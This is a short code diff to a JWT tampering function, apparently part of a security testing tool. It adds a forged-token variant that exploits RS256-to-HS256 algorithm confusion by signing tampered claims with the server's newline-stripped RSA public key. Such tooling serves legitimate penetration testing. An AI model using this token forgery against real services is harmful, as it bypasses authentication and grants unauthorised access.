@@ -171,8 +171,14 @@ def jwt_tamper(
                 signing_input = f"{_encode_segment(hdr)}.{_encode_segment(tampered_claims)}"
                 variants["hs256"] = {
                     "token": f"{signing_input}.{_sign_hs256(signing_input, secret)}",
-                    "note": "RS256->HS256 confusion: HMAC-SHA256 signed with the server's RSA public key (PEM) as the secret",
+                    "note": "RS256->HS256 confusion: HMAC-SHA256 signed with the server's RSA public key (raw PEM bytes)",
                 }
+                stripped = secret.rstrip(b"\r\n")
+                if stripped and stripped != secret:
+                    variants["hs256_stripped"] = {
+                        "token": f"{signing_input}.{_sign_hs256(signing_input, stripped)}",
+                        "note": "RS256->HS256 confusion: HMAC-SHA256 signed with trailing-newline-stripped PEM bytes (matches servers using .strip())",
+                    }
             except OSError as exc:
                 warnings.append(f"hs256 variant skipped: cannot read pubkey_file: {exc}")
         else:
